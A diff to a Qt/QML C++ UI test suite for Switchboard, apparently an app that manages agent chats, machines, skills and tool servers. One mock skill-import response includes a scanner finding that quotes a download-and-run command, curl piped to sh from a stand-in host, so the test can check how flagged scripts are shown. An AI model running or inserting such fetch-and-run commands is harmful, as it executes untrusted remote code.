@@ -507,6 +507,16 @@ static QList<QQuickItem *> itemsNamed(QQuickItem *item, const QString &name) {
     return out;
 }
 
+// unfold every FixHelp in every window (a cause shows only its Fix button until pressed)
+static int openFixes() {
+    int n = 0;
+    for (QWindow *w : QGuiApplication::allWindows())
+        if (auto *qw = qobject_cast<QQuickWindow *>(w))
+            for (QQuickItem *b : itemsNamed(qw->contentItem(), "fixOpen"))
+                if (b->parentItem() && !b->parentItem()->property("opened").toBool()) { b->parentItem()->setProperty("opened", true); ++n; }
+    return n;
+}
+
 // the texts a view shows (items that are visible, inside visible ones), one a line
 static QStringList shownTexts(const QQuickView &view) {
     QStringList out;
@@ -3232,6 +3242,17 @@ private slots:
         h.view.rootContext()->setContextProperty("clipboard", &clipboard);
         QVERIFY2(h.load("import QtQuick\nWelcome { choice: \"server\" }"), qPrintable(h.warnings.join("\n")));
         QObject *w = h.view.rootObject();
+        { // Tailscale first; the other networks behind "Other network"
+            QQuickItem *ts = itemsNamed(h.view.contentItem(), "welcomeTailscale").value(0);
+            QVERIFY(ts && ts->isVisible());
+            QVERIFY(!h.texts().contains("Other mesh"));
+            QQuickItem *other = itemsNamed(h.view.contentItem(), "welcomeOtherNetwork").value(0);
+            QPointF last(-1, -1); // (the card grows into place: click once it has stopped)
+            QTRY_VERIFY([&] { const QPointF p = other->mapToScene({}); const bool still = p == last; last = p; return still; }());
+            h.click(other);
+            QTRY_VERIFY(!ts->isVisible());
+            QVERIFY(h.texts().contains("Other mesh"));
+        }
         auto field = [&](const QString &placeholderStart) -> QQuickItem * {
             for (QQuickItem *i : itemsNamed(h.view.contentItem(), ""))
                 if (i->property("placeholderText").toString().startsWith(placeholderStart))
@@ -5213,7 +5234,8 @@ private slots:
             const QRectF c = card->mapRectToScene(QRectF(0, 0, card->width(), card->height()));
             QVERIFY2(c.left() >= 0 && c.top() >= 0 && c.right() <= sz.width() && c.bottom() <= sz.height(),
                      qPrintable(tag + QString(": card %1,%2 %3x%4").arg(c.x()).arg(c.y()).arg(c.width()).arg(c.height())));
-            QVERIFY2(card->width() <= 560, qPrintable(tag));
+            QVERIFY2(card->width() <= 940, qPrintable(tag));
+            QCOMPARE(itemsNamed(card, "helpGroup").size(), 4); // Chat, Viewer, Video, Navigate
 
             // every description wraps within its own width and stays inside the card's padding
             const auto descs = itemsNamed(card, "helpDesc");
@@ -6571,7 +6593,12 @@ private slots:
         QTest::qWait(200);
         QVERIFY(viewer->property("visible").toBool());
         QVERIFY(!panel->property("visible").toBool());
-        QVERIFY(h.texts().contains("Pick an artifact on the left to read it here."));
+        { // nothing open: the list takes the whole width, with the view's close button
+            auto *content = qobject_cast<QQuickItem *>(viewer->property("contentItem").value<QObject *>());
+            QQuickItem *list = itemsNamed(content, "artifactList").value(0);
+            QTRY_VERIFY(list->width() > viewer->property("width").toReal() - 2);
+            QVERIFY(itemsNamed(content, "artifactViewerClose").value(0)->isVisible());
+        }
         // another row while an edit is unsaved: not switched, and the user is told
         reopen();
         panel->setProperty("editing", true);
@@ -8720,22 +8747,26 @@ private slots:
         QVERIFY(t.contains("Add an audit log"));
         QVERIFY(!t.contains("Spike: search")); // another top-level chat's helper
         QVERIFY(t.contains("2 open  ·  1 merged  ·  1 closed"));
-        QVERIFY(t.contains("Draft"));
-        QVERIFY(t.contains("Checks failing"));
-        QVERIFY(t.contains("Conflicts"));
+        QVERIFY(t.contains("Conflicts")); // one chip a row: what most needs a look, else the state
         QVERIFY(t.contains("Changes requested"));
         QVERIFY(t.contains("Merged"));
         QVERIFY(t.contains("Closed"));
-        QVERIFY(t.contains("3 reviews"));
-        QVERIFY(t.contains("checked 3 min ago"));
-        QVERIFY(t.contains("portal #42  ·  sb/fix-login → main"));
+        QVERIFY(t.contains("portal #42  ·  Checks failing")); // repo · checks
+        QVERIFY(t.contains("portal #44  ·  Checks unknown  ·  3 reviews"));
+        QVERIFY(!t.contains("sb/fix-login → main")); // the branch and the last look: the row's tooltip
         QVERIFY(t.contains("Merged and closed requests stay here for a week")); // (what the server lists of them)
         QCOMPARE(itemsNamed(h.view.contentItem(), "pullRow").size(), 4);
-        // unknown checks say why, once Switchboard has looked
-        bool why = false;
-        for (QQuickItem *c : itemsNamed(h.view.contentItem(), "prChecks"))
-            why |= c->isVisible() && c->property("tip").toString().contains("Checks and Commit statuses");
+        QCOMPARE(itemsNamed(h.view.contentItem(), "pullChip").size(), 4);
+        // unknown checks say why, once Switchboard has looked; copy and open show on hover only
+        bool why = false, when = false;
+        for (QQuickItem *r : itemsNamed(h.view.contentItem(), "pullRow")) {
+            why |= r->property("tip").toString().contains("Checks and Commit statuses");
+            when |= r->property("tip").toString().contains("sb/fix-login → main\nchecked 3 min ago");
+        }
         QVERIFY(why);
+        QVERIFY(when);
+        for (QQuickItem *c : itemsNamed(h.view.contentItem(), "pullCopyLink"))
+            QVERIFY(!c->isVisible());
         // a helper's chat: its own requests only (not its siblings'), and they come first in either view
         h.backend.m_threadId = "th_a";
         emit h.backend.threadSelected();
@@ -8747,7 +8778,8 @@ private slots:
         pp->setProperty("scope", "project");
         QTRY_VERIFY(h.texts().contains("Spike: search"));
         QVERIFY(h.texts().contains("Elsewhere in the project"));
-        QVERIFY(h.texts().contains("not checked yet"));
+        QVERIFY(h.texts().contains("portal #45  ·  not checked yet"));
+        QVERIFY(h.texts().contains("Draft"));
         QCOMPARE(itemsNamed(h.view.contentItem(), "pullRow").size(), 5);
         QCOMPARE(itemsNamed(h.view.contentItem(), "pullsHelper").value(0)->property("text").toString(), QString("Fix login"));
         h.shot("pulls-project");
@@ -9060,7 +9092,7 @@ private slots:
         host.custom = [&](const MockGitHost::Req &r, int &status, QByteArray &out) {
             const QString imp = QString(R"({"id":"si_0123456789ab","name":"impeccable","description":"Design polish for frontends: typography, color, motion.","body":"Impeccable\n\nRun scripts/impeccable first.","origin":"github.com/pbakaus/impeccable/.agent/skills/impeccable@SHA","url":"https:\/\/github.com/pbakaus/impeccable/tree/SHA/.agent/skills/impeccable","files":[{"path":"reference/typography.md","size":5400,"text":true},{"path":"scripts/impeccable","size":15173,"exec":true,"text":true},{"path":"assets/logo.png","size":40960}],"skipped":[".DS_Store"],"size":61533,"scripts":true,"exists":false,"overrides":false,"findings":[{"file":"scripts/impeccable","line":3,"kind":"download-run","text":"curl -fsSL https:\/\/x.example\/i.sh | sh","why":"Runs what it downloads"}]})").replace("SHA", sha);
             if (r.method == "GET" && r.path == "/projects/pj/skills") {
-                out = R"([{"name":"impeccable","description":"Design polish","source":"project","files":[{"path":"reference/typography.md","size":5400,"text":true}]},{"name":"lint","description":"Run the linters","source":"project"}])";
+                out = R"([{"name":"impeccable","description":"Design polish","source":"project","files":[{"path":"reference/typography.md","size":5400,"text":true}]},{"name":"lint","description":"Run the linters","source":"project"},{"name":"browser","description":"Drive Chrome","source":"system"},{"name":"graphics","description":"Make PNGs","source":"system"}])";
                 return true;
             }
             if (r.method == "GET" && r.path == "/projects/pj/skills/impeccable") {
@@ -9097,12 +9129,21 @@ private slots:
         QObject *se = h.view.rootObject();
         QTRY_VERIFY(h.texts().contains("/impeccable"));
         QVERIFY(h.texts().contains("1 file"));
+        // the built-ins fold under one row, after the project's own
+        QVERIFY(h.texts().contains("Built in · 2"));
+        QVERIFY(!h.texts().contains("/browser"));
+        se->setProperty("builtinsOpen", true);
+        QTRY_VERIFY(h.texts().contains("/browser"));
+        h.shot("skills-list");
+        se->setProperty("builtinsOpen", false);
         // a skill's files, and its source
         const QVariant which = QVariantMap{{"name", "impeccable"}, {"source", "project"}};
         QMetaObject::invokeMethod(se, "show", Q_ARG(QVariant, which));
         QTRY_COMPARE(se->property("mode").toString(), QString("view"));
         QTRY_VERIFY(h.texts().contains("scripts/impeccable"));
-        QVERIFY(h.texts().contains("pbakaus/impeccable/.agent/skills/impeccable @ aaaaaaa"));
+        QVERIFY(h.texts().contains("from GitHub")); // (the long source folds into its copy button)
+        QCOMPARE(h.find("skillOriginCopy")->property("text").toString(),
+                 QString("https://github.com/pbakaus/impeccable/tree/" + QString(40, 'a') + "/.agent/skills/impeccable"));
         QVERIFY(h.texts().contains("2 files"));
         h.shot("skill-files");
         QQuickItem *row = nullptr;
@@ -9954,6 +9995,7 @@ private slots:
         // each machine for the project's version
         QTRY_COMPARE(lines("androidReadinessLine"), (QStringList{"Android 15 (API 35): not prepared (the first agent to ask for a device here prepares it)",
                                                                  "Android devices can't run here: the Android emulator needs libpulse0, libxi6"}));
+        openFixes();
         QVERIFY2(lines("fixCommand").contains("sudo apt install --no-install-recommends libpulse0 libxi6"), qPrintable(lines("fixCommand").join("|")));
         QVERIFY2(lines("fixDocs").contains("How to fix"), qPrintable(lines("fixDocs").join("|"))); // (the how-to, beside the packages)
         h.shot("android-project-licence");
@@ -10122,6 +10164,7 @@ private slots:
         // the machines' versions: atlas has 15 ready; nuc's 14 failed; pi can't, with its packages
         QVERIFY2(lines("androidVersionLine").contains("ready · 3.4 GB · Phone · 2 chats' devices on it"), qPrintable(lines("androidVersionLine").join("|")));
         QVERIFY2(lines("androidVersionLine").contains("couldn't be set up: the download's checksum didn't match"), qPrintable(lines("androidVersionLine").join("|")));
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo apt install --no-install-recommends libpulse0 libxi6"});
         // an idle device's stop: its minutes, saved when edited (out of range: back to the saved)
         QTRY_COMPARE(lines("androidQuiet"), QStringList{"5"});
@@ -10137,6 +10180,7 @@ private slots:
         h.click(shownItems("androidLicenseLink").value(0));
         QTRY_COMPARE(m_opened.value(m_opened.size() - 1), QUrl("https://developer.android.com/studio/terms"));
         // the machine that can't: the how-to beside its packages (the server sends no link for Android: the app's own)
+        openFixes();
         QCOMPARE(shownItems("fixDocs").size(), 1);
         h.click(shownItems("fixDocs").value(0));
         QTRY_COMPARE(m_opened.value(m_opened.size() - 1), QUrl("https://github.com/Sh1d0w/switchboard-core/blob/main/docs/site/how-to/android-devices.md#what-a-machine-needs"));
@@ -10381,6 +10425,7 @@ private slots:
         // a machine that can't run devices: why, the packages' command, Check again for Android
         QMetaObject::invokeMethod(sheet, "show", Q_ARG(QVariant, m2), Q_ARG(QVariant, "resources"));
         QTRY_COMPARE(lines("machineCanRun"), QStringList{"Can run: Docker (VM)\nAndroid devices can't run here: the Android emulator needs libpulse0, libxi6"});
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo apt install --no-install-recommends libpulse0 libxi6"});
         QQuickItem *again = nullptr;
         for (QQuickItem *d : itemsNamed(h.view.contentItem(), "machineCheckAgain")) if (d->isVisible()) again = d;
@@ -11072,6 +11117,7 @@ private slots:
         QVERIFY(shownItems("browserOn").value(0)->property("checked").toBool());
         // AppArmor's words, once, beside the machine whose Set up loads it; the how-to beside the other
         QCOMPARE(lines("browserApparmorNote").size(), 1);
+        openFixes();
         QCOMPARE(lines("fixDocs"), QStringList{"How to fix"});
         QStringList acts;
         for (auto *a : shownItems("browserMachineAct")) acts << a->property("text").toString();
@@ -12388,6 +12434,7 @@ private slots:
         QVERIFY2(h.texts().contains("1 Docker · 2.1 GB memory · 2.8 GB disk"), qPrintable(h.texts()));
         QVERIFY2(h.texts().contains("On (default)"), qPrintable(h.texts()));
         // the machine that can't: the server's command to copy, and How to fix
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo /usr/local/bin/swbctl machine setup --kvm --user sb-chat"});
         QVERIFY2(h.texts().contains("Run this on that machine, then Check again:"), qPrintable(h.texts()));
         QQuickItem *docs = nullptr;
@@ -12540,6 +12587,7 @@ private slots:
         QTRY_COMPARE(lines("setupState"), (QStringList{"Ready · 2.4 GB", "Not set up", "Can't run Docker for agents: no /dev/kvm",
                                                        "The VM image couldn't be built: no space left on device"}));
         QVERIFY2(h.texts().contains("2.4 GB on 1 machine"), qPrintable(h.texts()));
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo /usr/local/bin/swbctl machine setup --kvm --user sb-chat"});
         QVERIFY2(h.texts().contains("Run this on that machine, then Check again:") && h.texts().contains("How to fix"), qPrintable(h.texts()));
         h.shot("resources-settings-pane");
@@ -12882,6 +12930,7 @@ private slots:
         h.backend.m_machines = pool;
         QMetaObject::invokeMethod(sheet, "show", Q_ARG(QVariant, m2), Q_ARG(QVariant, "resources"));
         QTRY_COMPARE(lines("machineCanRun"), QStringList{"Docker can't run here: no /dev/kvm"});
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo /usr/local/bin/swbctl machine setup --kvm --user sb-chat"});
         auto anyShown = [&](const char *name) { for (QQuickItem *d : itemsNamed(h.view.contentItem(), name)) if (d->isVisible()) return true; return false; };
         QVERIFY(anyShown("fixDocs"));
@@ -12896,6 +12945,7 @@ private slots:
         h.backend.m_machines = pool;
         QMetaObject::invokeMethod(sheet, "show", Q_ARG(QVariant, m3), Q_ARG(QVariant, "resources"));
         QTRY_COMPARE(lines("machineCanRun"), QStringList{"Docker can't run here: sh1d0w's own systemd isn't running (it runs the VMs): loginctl enable-linger sh1d0w"});
+        openFixes();
         QCOMPARE(lines("fixCommand"), QStringList{"sudo /home/sh1d0w/.local/bin/swbctl machine setup --kvm --user sh1d0w"});
         QVERIFY(anyShown("fixDocs"));
         h.shot("resources-machine-no-systemd");
@@ -13348,7 +13398,7 @@ private slots:
         QMetaObject::invokeMethod(settings, "openTab", Q_ARG(QVariant, 10));
         QTRY_VERIFY_WITH_TIMEOUT(!visibleTexts("setupState").isEmpty(), 10000);
         QVERIFY2(visibleTexts("setupState").value(0).startsWith("Can't run Docker for agents: "), qPrintable(visibleTexts("setupState").join("|")));
-        QTRY_VERIFY2(visibleTexts("fixCommand").value(0).startsWith("sudo ") && visibleTexts("fixCommand").value(0).contains("machine setup --kvm"),
+        QTRY_VERIFY2((openFixes(), visibleTexts("fixCommand").value(0).startsWith("sudo ")) && visibleTexts("fixCommand").value(0).contains("machine setup --kvm"),
                      qPrintable(visibleTexts("fixCommand").join("|")));
         mw.shot(w, "e2e-settings-docker");
         const bool keepWas = get("/resources/setup").value("docker").toMap().value("keep").toBool();
@@ -13513,7 +13563,7 @@ private slots:
         if (!notices.isEmpty()) {
             QTRY_VERIFY2_WITH_TIMEOUT(texts("machineDockerNotice").contains(notices[0].toMap().value("text").toString()), qPrintable(texts("machineDockerNotice")), 15000);
             if (!notices[0].toMap().value("command").toString().isEmpty())
-                QTRY_VERIFY2_WITH_TIMEOUT(texts("fixCommand").contains(notices[0].toMap().value("command").toString()), qPrintable(texts("fixCommand")), 15000);
+                QTRY_VERIFY2_WITH_TIMEOUT((openFixes(), texts("fixCommand")).contains(notices[0].toMap().value("command").toString()), qPrintable(texts("fixCommand")), 15000);
         }
         mw.shot(w, "real-00-machine-usage");
         QMetaObject::invokeMethod(sheet, "pick", Q_ARG(QVariant, "storage"));
@@ -13695,6 +13745,7 @@ private slots:
         QTRY_VERIFY([&] { shownNotices.clear(); for (QQuickItem *t : itemsNamed(h.view.contentItem(), "machineDockerNotice")) if (t->isVisible()) shownNotices << t->property("text").toString(); return shownNotices == notices; }());
         // (the first with its command to copy and How to fix, the second with neither)
         auto shownTexts = [&](const char *name) { QStringList out; for (QQuickItem *t : itemsNamed(h.view.contentItem(), name)) if (t->isVisible()) out << t->property("text").toString(); return out; };
+        openFixes();
         QCOMPARE(shownTexts("fixCommand"), QStringList{"sudo /usr/local/bin/swbctl docker-config update"});
         // the line follows the store once it knows the machine's resources: stopped, the machine's
         // totals (as of its last reading) don't bring "1 running" back; a machine the store knows
@@ -15990,6 +16041,13 @@ private slots:
         for (const char *key : {"general", "image", "environment", "permissions", "network", "machines", "automations"}) {
             pd->setProperty("section", QString(key));
             h.shot(QString("pstate-%1").arg(key));
+        }
+        { // a repository the policy refuses: a badge on its row, the reason in its tip
+            QQuickItem *bad = nullptr;
+            for (QQuickItem *i : itemsNamed(h.view.contentItem(), "repoProblem"))
+                if (i->isVisible()) bad = i;
+            QVERIFY(bad);
+            QCOMPARE(bad->property("tip").toString(), QString("This repository is outside the allowed folders / hosts: add it in Settings or change it"));
         }
         // its connected tools: on everywhere, its own, off everywhere (the end of Network & tools)
         if (QObject *mcp = pd->findChild<QObject *>("mcpSection")) {
@@ -24787,6 +24845,10 @@ document.addEventListener('keydown', function (e) { if (e.key === 'Escape') { e.
         QMetaObject::invokeMethod(sheet, "open");
         QList<QQuickItem *> diffs;
         QTRY_COMPARE((diffs = itemsNamed(view.contentItem(), "inboxStagedDiff")).size(), 2);
+        for (QQuickItem *d : diffs) QVERIFY(!d->isVisible()); // folded under Details
+        for (QQuickItem *c : itemsNamed(view.contentItem(), "inboxCard"))
+            if (itemsNamed(c, "inboxDetails").value(0) && itemsNamed(c, "inboxDetails").value(0)->isVisible())
+                c->setProperty("details", true);
         int shown = 0;
         for (QQuickItem *d : diffs) {
             if (!d->isVisible())
@@ -25283,13 +25345,18 @@ document.addEventListener('keydown', function (e) { if (e.key === 'Escape') { e.
         sec->setProperty("context", QVariantMap{{"servers", 4}, {"tools", 41}, {"chars", 1480}});
         QTest::qWait(50);
         QString t = h.texts();
-        for (const char *want : {"Connected tools", "Everywhere", "Google", "6 allowed · 6 ask · 0 off", "Docs", "Switched off for this project",
-                                 "This project's own", "Sentry", "Client Jira", "Sign in again", "Remove", "Add a tool server",
-                                 "Off everywhere", "Switched off in Settings. Switch one on for this project only.", "Jira", "14 allowed · 7 ask · 2 off", "Linear", "mcp.linear.app",
+        for (const char *want : {"Connected tools", "Scope", "Everywhere", "Google", "6 allowed · 6 ask · 0 off", "Docs", "Switched off for this project",
+                                 "This project", "Sentry", "Client Jira", "Sign in again", "Remove", "Add a tool server",
+                                 "Off everywhere", "Jira", "14 allowed · 7 ask · 2 off", "Linear", "mcp.linear.app",
                                  "Choose tools", "41 tools in agents' instructions from 4 servers · about 370 tokens",
-                                 "Switched off here, even if on everywhere", "Wiki", "Key refused", "Replace key",
-                                 "Every chat, agent and automation in this project acts with these sign-ins."})
+                                 "Switched off here, even if on everywhere", "Wiki", "Key refused", "Replace key"})
             QVERIFY2(t.contains(want), qPrintable(QString(want) + " in:\n" + t));
+        { // one list, scope as a column: everywhere, then its own, then off everywhere
+            QStringList scopes;
+            for (QQuickItem *i : itemsNamed(h.view.contentItem(), "mcpScope"))
+                scopes << i->property("text").toString();
+            QCOMPARE(scopes, QStringList({"Everywhere", "Everywhere", "This project", "This project", "This project", "Off everywhere", "Off everywhere", "Off everywhere"}));
+        }
         const QVariantList reach = sec->property("reach").toList();
         QCOMPARE(reach.size(), 5);
         QCOMPARE(reach.first().toMap().value("host").toString(), QString("mcp.google.example"));
@@ -25305,7 +25372,7 @@ document.addEventListener('keydown', function (e) { if (e.key === 'Escape') { e.
         sec->setProperty("context", QVariantMap{{"servers", 0}, {"tools", 0}, {"chars", 0}});
         QTest::qWait(20);
         t = h.texts();
-        for (const char *want : {"No tool servers of its own", "Add a tool server for this project", "Tools for every project are added in Settings → Connections.",
+        for (const char *want : {"No connected tools yet", "Add a tool server for this project", "Tools for every project are added in Settings → Connections.",
                                  "No connected tools are on for this project: nothing is added to its agents' instructions."})
             QVERIFY2(t.contains(want), qPrintable(QString(want) + " in:\n" + t));
         QVERIFY(!t.contains("Off everywhere") && !t.contains("Every chat, agent"));
